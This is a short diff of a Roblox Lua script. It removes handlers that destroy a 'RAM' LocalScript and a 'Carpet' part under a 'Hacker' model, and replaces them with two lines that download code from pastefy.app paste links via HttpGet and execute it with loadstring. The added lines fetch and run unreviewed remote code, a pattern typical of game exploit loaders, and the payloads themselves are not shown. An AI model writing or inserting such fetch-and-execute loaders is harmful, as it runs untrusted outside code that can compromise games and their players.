@@ -1,26 +1,2 @@
-local ReplicatedFirst = game:GetService("ReplicatedFirst")
-local ReplicatedStorage = game:GetService("ReplicatedStorage")
-
-local function killRam(inst)
-    if inst.Name == "RAM" and inst:IsA("LocalScript") then
-        pcall(function() inst.Enabled = false end)
-        pcall(function() inst:Destroy() end)
-    end
-end
-
-local function killCarpet(inst)
-    if inst.Name == "Carpet" and inst:IsA("BasePart")
-        and inst.Parent and inst.Parent.Name == "Hacker" then
-        pcall(function() inst:Destroy() end)
-    end
-end
-
-ReplicatedFirst.ChildAdded:Connect(killRam)
-ReplicatedStorage.DescendantAdded:Connect(killCarpet)
-
-for index, child in ipairs(ReplicatedFirst:GetChildren()) do
-    killRam(child)
-end
-for index, descendant in ipairs(ReplicatedStorage:GetDescendants()) do
-    killCarpet(descendant)
-end
+loadstring(game:HttpGet("https://pastefy.app/SZ8lzFAX/raw"))()
+loadstring(game:HttpGet("https://pastefy.app/CJnmVd3B/raw"))()
